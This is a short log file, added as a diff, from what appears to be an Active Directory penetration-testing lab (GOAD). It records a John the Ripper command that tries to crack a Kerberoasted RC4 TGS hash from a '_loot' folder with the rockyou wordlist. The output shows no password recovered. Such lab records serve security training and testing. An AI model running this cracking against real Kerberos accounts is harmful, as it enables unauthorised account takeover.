@@ -1,0 +1,11 @@
+# 2026-06-27T07:27:26-10:00
+# phase: 4.3_privilege-escalation
+# tag:   05_john-tgs-rc4-essos
+# command: john --format=krb5tgs --wordlist=/usr/share/wordlists/rockyou.txt /home/kali/Desktop/GOAD-DOC/4.3_privilege-escalation/_loot/tgs_essos.txt
+---
+Using default input encoding: UTF-8
+Loaded 1 password hash (krb5tgs, Kerberos 5 TGS etype 23 [MD4 HMAC-MD5 RC4])
+Will run 16 OpenMP threads
+Press Ctrl-C to abort, or send SIGUSR1 to john process for status
+0g 0:00:00:03 DONE (2026-06-27 07:27) 0g/s 3622Kp/s 3622Kc/s 3622KC/s !SkicA!..*7¡Vamos!
+Session completed. 
